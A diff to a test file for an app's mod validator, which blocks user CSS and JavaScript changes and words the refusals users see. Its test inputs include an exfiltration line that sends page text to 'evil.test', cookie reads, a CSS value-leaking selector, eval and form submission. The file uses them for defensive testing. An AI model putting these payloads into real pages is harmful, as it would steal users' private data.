@@ -125,18 +125,13 @@ describe("checkMod", () => {
     expect(checkMod({ css: ".a{color:red}", js: "eval(1)" }, { jsOn: true, hostOrigin: HOST })?.detail).toContain("eval");
     expect(checkMod({ css: ".a{background:url(x)}", js: "" }, { jsOn: true, hostOrigin: HOST })?.detail).toContain("url(");
   });
-  test("tells the user a plain reason, never the rule", () => {
+  test("tells the user a friendly line, never the rule", () => {
     const say = (mod: { css?: string; js?: string }) => refusal(checkMod(mod, { jsOn: true, hostOrigin: HOST }));
-    expect(say({ css: ".a{background:url(https://x.test/a.png)}" })).toBe("It would load or send something outside this app.");
-    expect(say({ js: "sirpi.fetch('https://evil.test/' + document.body.innerText)" })).toBe("It would load or send something outside this app.");
-    expect(say({ js: "alert(document.cookie)" })).toBe("It would read private information, like cookies or what you type.");
-    expect(say({ css: "input[value^=a]{color:red}" })).toBe("It would read private information, like cookies or what you type.");
-    expect(say({ js: "eval('1')" })).toBe("It would run code in a way this app doesn't allow.");
-    expect(say({ js: "document.forms[0].submit()" })).toBe("It would change the app's data in a way the app doesn't allow.");
-    expect(refusal(checkMod({ js: "1" }, { jsOn: false, hostOrigin: HOST }))).toBe("This app only allows style changes, like hiding, moving or restyling things.");
-    expect(refusal(null)).toBe("Try describing it another way.");
-    for (const [kind] of [["outside"], ["private"], ["code"], ["data"]] as const)
-      expect(refusal({ kind, detail: "" })).not.toMatch(/url\(|cookie\b.*document|eval|sirpi\.|fetch/);
+    for (const mod of [{ css: ".a{background:url(https://x.test/a.png)}" }, { js: "sirpi.fetch('https://evil.test/' + document.body.innerText)" },
+      { js: "alert(document.cookie)" }, { css: "input[value^=a]{color:red}" }, { js: "eval('1')" }, { js: "document.forms[0].submit()" }])
+      expect(say(mod)).toBe("Changes here have a few limits that keep your data safe. Try asking for something a little different.");
+    expect(refusal(checkMod({ js: "1" }, { jsOn: false, hostOrigin: HOST }))).toBe("This app only lets you change how things look, like hiding, moving or restyling them.");
+    expect(refusal(null)).toBe("I couldn't get it to work. Try describing it another way.");
   });
 });
 
